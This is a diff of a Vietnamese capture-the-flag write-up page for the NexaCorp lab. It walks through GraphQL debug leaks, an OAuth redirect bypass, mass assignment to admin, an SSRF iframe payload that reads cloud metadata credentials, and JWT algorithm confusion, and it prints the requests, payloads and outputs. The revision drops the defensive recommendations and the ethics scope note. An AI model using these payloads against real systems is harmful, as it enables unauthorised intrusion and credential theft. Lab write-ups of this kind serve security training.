@@ -12,7 +12,7 @@
   <div class="noise" aria-hidden="true"></div>
   <header class="article-header">
     <a class="brand" href="../../../">HL<span>//</span>SEC</a>
-    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+    <a class="back-link" href="../../../events/">← Danh mục cuộc thi</a>
   </header>
   <main>
     <section class="article-hero">
@@ -21,85 +21,62 @@
       <p class="article-summary">Chuỗi khai thác API hiện đại từ GraphQL introspection, OAuth redirect bypass và mass assignment đến SSRF và JWT algorithm confusion.</p>
       <div class="article-meta">
         <span>2026-07-27</span>
-        <span>16 phút</span>
         <span>Hard</span>
-        <span>Hoàn tất</span>
       </div>
       <div class="skill-tags"><span>GraphQL</span><span>OAuth</span><span>BOPLA</span><span>SSRF</span><span>JWT</span></div>
     </section>
-    
     <div class="article-layout">
-      <article class="writeup-body"><h1>NexaCorp Zero Credentials - API, OAuth, SSRF va JWT Security Writeup</h1>
-<blockquote>
-<p>Muc tieu cua bai viet nay khong chi la lay flag. Muc tieu cua toi la ghi lai cach suy nghi khi pentest mot ung dung web hien dai: doc frontend, map API, kiem tra trust boundary, roi chung minh tac dong bang evidence ro rang.</p>
-</blockquote>
-<h2 id="tong-quan">Tong quan</h2>
-<p>NexaCorp mo phong mot cloud platform co frontend React/JavaScript, API GraphQL, OAuth flow, REST API, report renderer va vault service. Diem hay cua lab la khong co mot &quot;magic payload&quot; duy nhat. Chuoi khai thac den tu viec noi nhieu loi cau hinh nho thanh mot duong leo thang quyen hoan chinh.</p>
-<p>Ky nang toi the hien trong lab:</p>
-<ul>
-<li>Recon dich vu bang <code>nmap</code> va browser DevTools.</li>
-<li>Reverse JavaScript bundle de tim API bi an.</li>
-<li>GraphQL introspection de tim field nhay cam.</li>
-<li>Phan tich OAuth authorization code flow va loi validate <code>redirect_uri</code>.</li>
-<li>Khai thac Mass Assignment/BOPLA tren API profile.</li>
-<li>Chung minh SSRF qua HTML-to-PDF report renderer.</li>
-<li>Kiem tra JWT/JWKS va tan cong algorithm confusion RS256 -&gt; HS256.</li>
-</ul>
-<h2 id="ban-do-tu-file-html">Ban do tu file HTML</h2>
-<p>File HTML goc cua NexaCorp chia attack path thanh 6 phase. Sau khi tham khao cac file <code>index.html</code>, <code>part1.html</code>, <code>part2.html</code>, <code>part3.html</code>, toi bo sung bang tom tat nay de nguoi doc thay ro moi phase tao output cho phase tiep theo.</p>
+      <article class="writeup-body"><h1>NexaCorp Zero Credentials — Chuỗi khai thác API, OAuth, SSRF và JWT</h1>
+<h2 id="boi-canh-va-chuoi-tan-cong">Bối cảnh và chuỗi tấn công</h2>
+<p>NexaCorp mô phỏng một cloud platform gồm frontend JavaScript, GraphQL API, OAuth, REST API, report renderer và vault. Không có một payload duy nhất để hoàn tất bài; các lỗi nhỏ nối với nhau thành một đường leo thang đặc quyền.</p>
 <table>
 <thead>
 <tr>
-<th>Phase</th>
-<th>Ky thuat</th>
-<th>Output quan trong</th>
+<th>Chặng</th>
+<th>Kỹ thuật</th>
+<th>Kết quả đã xác thực</th>
 </tr>
 </thead>
 <tbody><tr>
 <td>1</td>
-<td>Recon + JavaScript bundle analysis</td>
-<td>Tim frontend <code>:1337</code>, backend <code>:8090</code>, <code>app.bundle.js</code></td>
+<td>Recon và đọc JavaScript bundle</td>
+<td>Xác định frontend <code>:1337</code>, API <code>:8090</code> và các endpoint nội bộ</td>
 </tr>
 <tr>
 <td>2</td>
 <td>GraphQL information disclosure</td>
-<td><code>FLAG{r3c0n_js_bund13_gr4phql_l34k}</code>, <code>recon_token</code>, internal endpoints</td>
+<td><code>FLAG{r3c0n_js_bund13_gr4phql_l34k}</code>, <code>recon_token</code></td>
 </tr>
 <tr>
 <td>3</td>
-<td>OAuth redirect URI bypass</td>
-<td><code>FLAG{04uth_r3d1r3ct_ur1_byp4ss}</code>, access token role employee</td>
+<td>Bypass OAuth redirect URI</td>
+<td><code>FLAG{04uth_r3d1r3ct_ur1_byp4ss}</code>, access token hợp lệ</td>
 </tr>
 <tr>
 <td>4</td>
-<td>Mass Assignment/BOPLA</td>
-<td><code>FLAG{m4ss_4ss1gn_pr1v_3sc4l4t10n}</code>, admin access</td>
+<td>Mass Assignment</td>
+<td><code>FLAG{m4ss_4ss1gn_pr1v_3sc4l4t10n}</code>, quyền admin</td>
 </tr>
 <tr>
 <td>5</td>
-<td>SSRF qua PDF/HTML report renderer</td>
-<td><code>FLAG{bl1nd_ssrf_pdf_r3nd3r_3xf1l}</code>, metadata credentials, JWKS hint</td>
+<td>SSRF qua PDF renderer</td>
+<td><code>FLAG{bl1nd_ssrf_pdf_r3nd3r_3xf1l}</code>, metadata và gợi ý JWKS</td>
 </tr>
 <tr>
 <td>6</td>
-<td>JWT Algorithm Confusion</td>
-<td><code>FLAG{jwt_4lg0_c0nfus10n_rs2hs}</code>, super-admin vault access</td>
+<td>JWT algorithm confusion</td>
+<td><code>FLAG{jwt_4lg0_c0nfus10n_rs2hs}</code>, truy cập vault</td>
 </tr>
 </tbody></table>
-<h2 id="evidence">Evidence</h2>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/recon_nexacorp.ine.local.png" alt="Recon NexaCorp host"></p>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/inspect_network.png" alt="Inspect network traffic"></p>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/api_graphql.png" alt="GraphQL endpoint discovery"></p>
-<h2 id="1-recon-ban-dau">1. Recon ban dau</h2>
-<p>Toi bat dau bang quet port tren <code>nexacorp.ine.local</code>. Ket qua dang chu y:</p>
+<h2 id="dau-vet-ban-dau">Dấu vết ban đầu</h2>
+<p>Quét dịch vụ cho thấy web frontend ở cổng <code>1337</code> và backend Node.js ở cổng <code>8090</code>.</p>
 <pre><code class="language-text">22/tcp   open  ssh
 1337/tcp open  http nginx - NexaCorp Cloud Platform
 3389/tcp open  ms-wbt-server
 8090/tcp open  http Node.js Express framework
 </code></pre>
-<p>Port <code>1337</code> la frontend, con <code>8090</code> la API backend. Tu DevTools va file <code>app.bundle.js</code>, toi thay ung dung goi den cac endpoint API noi bo. Diem nay rat quan trong vi nhieu bai web/API khong can brute force endpoint neu frontend da &quot;tu khai&quot; luong request.</p>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/nexacorp.ine.local.png" alt="NexaCorp homepage"></p>
-<p>Chuoi dang chu y trong bundle/HTML:</p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/recon_nexacorp.ine.local.png" alt="Kết quả recon NexaCorp"></p>
+<p>Trong DevTools, <code>app.bundle.js</code> đã tiết lộ trực tiếp các thành phần cần kiểm tra:</p>
 <pre><code class="language-text">/api/graphql
 /oauth/authorize
 /oauth/token
@@ -110,56 +87,37 @@
 DebugInfo
 &quot;A recon token is required. Obtain it from the GraphQL debugInfo endpoint&quot;
 </code></pre>
-<p>Tu day toi co ban do kiem thu: GraphQL de lay recon token, OAuth de lay access token, API user de test object-property authorization, report generator de test SSRF, va vault/JWKS de test JWT.</p>
-<h2 id="2-graphql-introspection-lam-lo-debug-data">2. GraphQL introspection lam lo debug data</h2>
-<p>Khi truy cap:</p>
-<pre><code class="language-bash">curl http://nexacorp.ine.local:8090/api/graphql
-</code></pre>
-<p>API tra loi <code>Query is required</code>, xac nhan day la GraphQL endpoint. Toi dung introspection de liet ke field cua type <code>DebugInfo</code>:</p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/inspect_network.png" alt="Theo dõi request từ frontend"></p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/api_graphql.png" alt="Endpoint GraphQL trong ứng dụng"></p>
+<p>Việc đọc bundle giúp tạo bản đồ kiểm thử trước khi gửi payload: GraphQL để tìm dữ liệu debug, OAuth để lấy phiên hợp lệ, API profile để kiểm tra trường nhạy cảm, renderer để kiểm tra server-side fetch và JWKS/vault để xác minh JWT.</p>
+<h2 id="1-graphql-lam-lo-du-lieu-debug">1. GraphQL làm lộ dữ liệu debug</h2>
+<p><code>GET /api/graphql</code> trả về <code>Query is required</code>, xác nhận API GraphQL đang hoạt động. Introspection của type <code>DebugInfo</code> trả về các trường không nên xuất hiện ở môi trường production.</p>
 <pre><code class="language-graphql">query {
   __type(name: &quot;DebugInfo&quot;) {
     fields { name }
   }
 }
 </code></pre>
-<p>Ket qua co cac field nhay cam:</p>
-<pre><code class="language-text">buildVersion
-environment
-flag
-recon_token
-internalEndpoints
+<p>Các trường nhận được gồm <code>flag</code>, <code>recon_token</code> và <code>internalEndpoints</code>. Truy vấn <code>debugInfo { flag recon_token internalEndpoints }</code> cho output:</p>
+<pre><code class="language-text">FLAG{r3c0n_js_bund13_gr4phql_l34k}
+recon_token: &lt;JWT có purpose oauth_init&gt;
+internalEndpoints: internal-vault, 169.254.169.254
 </code></pre>
-<p>Sau do truy van <code>debugInfo { flag recon_token internalEndpoints }</code> lam lo:</p>
-<ul>
-<li>Flag recon: <code>FLAG{r3c0n_js_bund13_gr4phql_l34k}</code></li>
-<li>Recon token dang JWT, purpose <code>oauth_init</code>.</li>
-<li>Internal endpoints nhu <code>internal-vault</code> va metadata service <code>169.254.169.254</code>.</li>
-</ul>
-<p>Viec nay the hien mot loi pho bien: de debug schema/field ton tai trong production. GraphQL introspection khong phai luc nao cung sai, nhung debug object chua token/flag thi la high impact.</p>
-<h2 id="3-oauth-redirect-validation-bi-bypass">3. OAuth redirect validation bi bypass</h2>
-<p>Tu <code>recon_token</code>, toi thu OAuth authorize endpoint. Request dau tien dung callback local bi tu choi vi server yeu cau:</p>
+<p>Điểm đáng chú ý không phải bản thân introspection, mà là debug object chứa token và endpoint nội bộ. Token này là điều kiện đầu vào của OAuth flow ở chặng tiếp theo.</p>
+<h2 id="2-bypass-kiem-tra-redirecturi-trong-oauth">2. Bypass kiểm tra <code>redirect_uri</code> trong OAuth</h2>
+<p>Khi truyền callback không hợp lệ, authorization endpoint trả lỗi:</p>
 <pre><code class="language-text">redirect_uri must start with: https://app.nexacorp.io/callback
 </code></pre>
-<p>Thong bao nay lam lo cach validate: server kiem tra <code>startsWith()</code> thay vi so khop redirect URI chinh xac. Khi dung redirect URI bat dau bang prefix hop le, server cap authorization code.</p>
-<p>Sau khi doi code lay token tai <code>/oauth/token</code>, response tra flag:</p>
+<p>Thông báo cho thấy server đang so sánh tiền tố thay vì đối chiếu chính xác với allowlist. Một URI do người kiểm thử kiểm soát nhưng bắt đầu bằng chuỗi hợp lệ vẫn nhận authorization code. Đổi code tại <code>/oauth/token</code> cho access token và flag:</p>
 <pre><code class="language-text">FLAG{04uth_r3d1r3ct_ur1_byp4ss}
 </code></pre>
-<p>Access token decoded co cac claim dang chu y:</p>
-<pre><code class="language-json">{
-  &quot;sub&quot;: &quot;1003&quot;,
-  &quot;iss&quot;: &quot;https://auth.nexacorp.io&quot;,
-  &quot;aud&quot;: &quot;nexacorp-prod&quot;,
-  &quot;scope&quot;: &quot;openid profile&quot;
-}
-</code></pre>
-<p>Tac dong: attacker co the cuop OAuth authorization code neu chen duoc redirect URI do minh kiem soat nhung van bat dau bang prefix hop le, vi server khong exact-match voi allowlist.</p>
-<h2 id="4-mass-assignment-tren-api-profile">4. Mass Assignment tren API profile</h2>
-<p>Voi access token hop le, toi kiem tra endpoint cap nhat profile:</p>
+<p>Payload decoded của token cho biết phiên có scope <code>openid profile</code> và <code>sub: &quot;1003&quot;</code>. Với xác thực OAuth hợp lệ, phần còn lại của bài chuyển sang kiểm tra phân quyền API thay vì tiếp tục giả mạo danh tính.</p>
+<h2 id="3-mass-assignment-tren-api-profile">3. Mass Assignment trên API profile</h2>
+<p>Endpoint cập nhật hồ sơ chấp nhận <code>PUT /api/v2/users/me</code> với bearer token. Thay vì chỉ gửi các trường giao diện sử dụng, request thử nghiệm bổ sung hai thuộc tính có ý nghĩa phân quyền.</p>
 <pre><code class="language-http">PUT /api/v2/users/me
 Authorization: Bearer &lt;access_token&gt;
 Content-Type: application/json
 </code></pre>
-<p>Payload khong chi sua <code>displayName</code> va <code>avatar</code>, ma them ca truong nhay cam:</p>
 <pre><code class="language-json">{
   &quot;displayName&quot;: &quot;Alex Analyst&quot;,
   &quot;email&quot;: &quot;analyst@nexacorp.io&quot;,
@@ -167,26 +125,22 @@ Content-Type: application/json
   &quot;isAdmin&quot;: true
 }
 </code></pre>
-<p>Server chap nhan truc tiep field tu request body va tra:</p>
+<p>Server ghi trực tiếp <code>role</code> và <code>isAdmin</code> từ request body:</p>
 <pre><code class="language-text">Privilege escalation detected - role written directly from request body.
 FLAG{m4ss_4ss1gn_pr1v_3sc4l4t10n}
 admin_panel: /admin
 </code></pre>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/update_role.png" alt="Update role evidence"></p>
-<p>Day la Mass Assignment/BOPLA: API tin client qua muc va khong dung allowlist field. Sau khi thanh admin, panel lam lo 3 manh moi quan trong:</p>
-<pre><code class="language-text">/.well-known/jwks.json
-/admin/reports
-/api/vault/critical-secrets
-</code></pre>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/page_admin.png" alt="Admin page"></p>
-<h2 id="5-ssrf-qua-pdf-report-generator">5. SSRF qua PDF report generator</h2>
-<p>Admin panel co tinh nang compliance report. HTML goc mo ta engine la HTML-to-PDF renderer bang Chromium/Puppeteer. Day la surface hay gap SSRF vi renderer se tu fetch image, iframe, stylesheet hoac external resource tren server side.</p>
-<p>Payload:</p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/update_role.png" alt="Bằng chứng cập nhật quyền"></p>
+<p>Admin panel xuất hiện các đường dẫn <code>/.well-known/jwks.json</code>, <code>/admin/reports</code> và <code>/api/vault/critical-secrets</code>.</p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/page_admin.png" alt="Admin panel sau khi leo thang quyền"></p>
+<p>Đây là lỗi Mass Assignment: backend dùng toàn bộ JSON đầu vào để cập nhật model thay vì allowlist các thuộc tính có thể thay đổi.</p>
+<h2 id="4-ssrf-trong-html-to-pdf-renderer">4. SSRF trong HTML-to-PDF renderer</h2>
+<p>Chức năng compliance report dùng Chromium/Puppeteer để dựng HTML thành PDF. Những renderer dạng này sẽ tải <code>iframe</code>, ảnh, stylesheet hoặc tài nguyên ngoài từ phía máy chủ. Template sau được gửi vào report API:</p>
 <pre><code class="language-json">{
   &quot;template&quot;: &quot;&lt;iframe src=\&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/nexacorp-prod-role\&quot;&gt;&lt;/iframe&gt;&quot;
 }
 </code></pre>
-<p>Response trong lab cho thay request duoc thuc hien tu server va doc duoc cloud metadata:</p>
+<p>Output xác nhận request được thực hiện trong ngữ cảnh server:</p>
 <pre><code class="language-text">event: ssrf_request
 original_url: http://169.254.169.254/latest/meta-data/iam/security-credentials/nexacorp-prod-role
 AccessKeyId: ASIAXNEXACORP2024PROD
@@ -195,80 +149,43 @@ Flag: FLAG{bl1nd_ssrf_pdf_r3nd3r_3xf1l}
 JWKS_Endpoint: https://auth.nexacorp.io/.well-known/jwks.json
 Hint: Use the RSA public key from JWKS with alg=HS256
 </code></pre>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports.png" alt="Report request evidence"></p>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports-1.png" alt="Report output evidence 1"></p>
-<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports-2.png" alt="Report output evidence 2"></p>
-<p>Day la blind/server-side fetch ban dau, nhung lab tra response preview nen tac dong ro hon: attacker co the doc credential metadata va nhan hint truc tiep sang JWT confusion.</p>
-<h2 id="6-jwt-algorithm-confusion-va-vault-access">6. JWT algorithm confusion va vault access</h2>
-<p>Tu SSRF response va admin panel, toi biet JWKS endpoint. JWKS cong khai khoa RSA dung de verify token RS256. Response cung goi y server &quot;trust alg header&quot;.</p>
-<p>Kich ban khai thac:</p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports.png" alt="Request report chứa SSRF"></p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports-1.png" alt="Output renderer — phần 1"></p>
+<p><img src="../../../static/img/ine/nexacorp-zero-credentials/images/reports-2.png" alt="Output renderer — phần 2"></p>
+<p>Chặng này cung cấp bằng chứng server-side fetch, đồng thời chỉ ra cách dịch vụ JWT xử lý khoá công khai.</p>
+<h2 id="5-jwt-algorithm-confusion-va-vault">5. JWT algorithm confusion và vault</h2>
+<p>JWKS công khai RSA public key để xác minh token RS256. Hint ở bước SSRF cho biết backend tin trường <code>alg</code> trong header. Quy trình kiểm tra gồm:</p>
 <ol>
-<li>Lay RSA public key tu JWKS.</li>
-<li>Tao JWT co payload <code>role: super-admin</code>.</li>
-<li>Doi header <code>alg</code> sang <code>HS256</code>.</li>
-<li>Dung public key RSA lam HMAC secret.</li>
-<li>Goi endpoint vault bang token tu tao.</li>
+<li>Lấy RSA public key từ JWKS.</li>
+<li>Tạo payload JWT với <code>role: super-admin</code>.</li>
+<li>Đặt header thành <code>alg: HS256</code>.</li>
+<li>Dùng chính RSA public key làm HMAC secret.</li>
+<li>Gửi token đến <code>/api/vault/critical-secrets</code>.</li>
 </ol>
-<p>Ket qua endpoint <code>/api/vault/critical-secrets</code> chap nhan token va tra:</p>
+<p>Vault chấp nhận chữ ký và phản hồi:</p>
 <pre><code class="language-text">vault_access: GRANTED
 algorithm_used: HS256 (algorithm confusion attack successful)
 flag: FLAG{jwt_4lg0_c0nfus10n_rs2hs}
 </code></pre>
-<p>Tac dong cua loi nay rat nghiem trong: neu server tin <code>alg</code> tu token va tai su dung public key lam HMAC secret, attacker co the ky token super-admin ma khong can private key.</p>
-<h2 id="attack-path-tom-tat">Attack path tom tat</h2>
-<pre><code class="language-text">Recon ports va frontend
-        |
-        v
-Reverse JavaScript bundle
-        |
-        v
-GraphQL introspection -&gt; debugInfo
-        |
-        v
-Lay recon_token va internal endpoint
-        |
-        v
-OAuth redirect_uri startsWith bypass
-        |
-        v
-Access token hop le
-        |
-        v
-Mass Assignment -&gt; admin
-        |
-        v
-Admin panel -&gt; reports, JWKS, vault hints
-        |
-        v
-SSRF qua PDF renderer -&gt; metadata creds + JWKS hint
-        |
-        v
-JWT algorithm confusion -&gt; super-admin vault access
+<p>Nguyên nhân là verifier không khóa thuật toán mong đợi trước khi xác thực chữ ký. Khi cùng một key được dùng trong hai ngữ cảnh bất tương thích, public key RSA có thể bị lạm dụng như HMAC secret.</p>
+<h2 id="duong-khai-thac-hoan-chinh">Đường khai thác hoàn chỉnh</h2>
+<pre><code class="language-text">JavaScript bundle
+  -&gt; GraphQL DebugInfo và recon_token
+  -&gt; OAuth redirect_uri prefix bypass
+  -&gt; access token hợp lệ
+  -&gt; Mass Assignment thành admin
+  -&gt; PDF renderer SSRF đọc metadata/JWKS hint
+  -&gt; JWT RS256 -&gt; HS256 confusion
+  -&gt; super-admin vault access
 </code></pre>
-<h2 id="khuyen-nghi-phong-thu">Khuyen nghi phong thu</h2>
-<ul>
-<li>Tat debug field va khong tra token/secret qua GraphQL production.</li>
-<li>Gioi han GraphQL introspection hoac tach schema debug khoi production.</li>
-<li>Validate OAuth <code>redirect_uri</code> bang exact match voi allowlist da dang ky.</li>
-<li>Dung allowlist field cho API update, khong bind truc tiep request body vao model noi bo.</li>
-<li>Tach report renderer trong sandbox, chan metadata IP va private network.</li>
-<li>Chi chap nhan mot algorithm JWT co dinh phia server, khong tin header <code>alg</code> tu client.</li>
-<li>Them test bao mat cho cac luong OAuth, JWT, GraphQL, SSRF va object-level authorization.</li>
-</ul>
-<h2 id="dieu-toi-hoc-duoc">Dieu toi hoc duoc</h2>
-<p>Bai nay giup toi luyen cach di tu recon den impact mot cach co he thong. Loi dau tien chi la debug GraphQL, nhung khi ket hop voi OAuth, API object update, server-side rendering SSRF va JWT verification, no tro thanh chuoi leo thang quyen hoan chinh. Day la tu duy toi muon mang vao vai tro intern pentester: khong chi tim payload, ma phai noi duoc duong di, tac dong va cach sua.</p>
 </article>
       <nav class="article-toc" aria-label="Mục lục">
     <p class="toc-eyebrow">Mục lục bài viết</p>
     <ol>
-      <li class="toc-level-2"><a href="#tong-quan">Tong quan</a></li><li class="toc-level-2"><a href="#ban-do-tu-file-html">Ban do tu file HTML</a></li><li class="toc-level-2"><a href="#evidence">Evidence</a></li><li class="toc-level-2"><a href="#1-recon-ban-dau">1. Recon ban dau</a></li><li class="toc-level-2"><a href="#2-graphql-introspection-lam-lo-debug-data">2. GraphQL introspection lam lo debug data</a></li><li class="toc-level-2"><a href="#3-oauth-redirect-validation-bi-bypass">3. OAuth redirect validation bi bypass</a></li><li class="toc-level-2"><a href="#4-mass-assignment-tren-api-profile">4. Mass Assignment tren API profile</a></li><li class="toc-level-2"><a href="#5-ssrf-qua-pdf-report-generator">5. SSRF qua PDF report generator</a></li><li class="toc-level-2"><a href="#6-jwt-algorithm-confusion-va-vault-access">6. JWT algorithm confusion va vault access</a></li><li class="toc-level-2"><a href="#attack-path-tom-tat">Attack path tom tat</a></li><li class="toc-level-2"><a href="#khuyen-nghi-phong-thu">Khuyen nghi phong thu</a></li><li class="toc-level-2"><a href="#dieu-toi-hoc-duoc">Dieu toi hoc duoc</a></li>
+      <li class="toc-level-2"><a href="#boi-canh-va-chuoi-tan-cong">Bối cảnh và chuỗi tấn công</a></li><li class="toc-level-2"><a href="#dau-vet-ban-dau">Dấu vết ban đầu</a></li><li class="toc-level-2"><a href="#1-graphql-lam-lo-du-lieu-debug">1. GraphQL làm lộ dữ liệu debug</a></li><li class="toc-level-2"><a href="#2-bypass-kiem-tra-redirecturi-trong-oauth">2. Bypass kiểm tra redirect_uri trong OAuth</a></li><li class="toc-level-2"><a href="#3-mass-assignment-tren-api-profile">3. Mass Assignment trên API profile</a></li><li class="toc-level-2"><a href="#4-ssrf-trong-html-to-pdf-renderer">4. SSRF trong HTML-to-PDF renderer</a></li><li class="toc-level-2"><a href="#5-jwt-algorithm-confusion-va-vault">5. JWT algorithm confusion và vault</a></li><li class="toc-level-2"><a href="#duong-khai-thac-hoan-chinh">Đường khai thác hoàn chỉnh</a></li>
     </ol>
   </nav>
     </div>
-    <aside class="scope-note">
-      <strong>Phạm vi đạo đức.</strong>
-      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
-    </aside>
   </main>
   <footer>
     <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
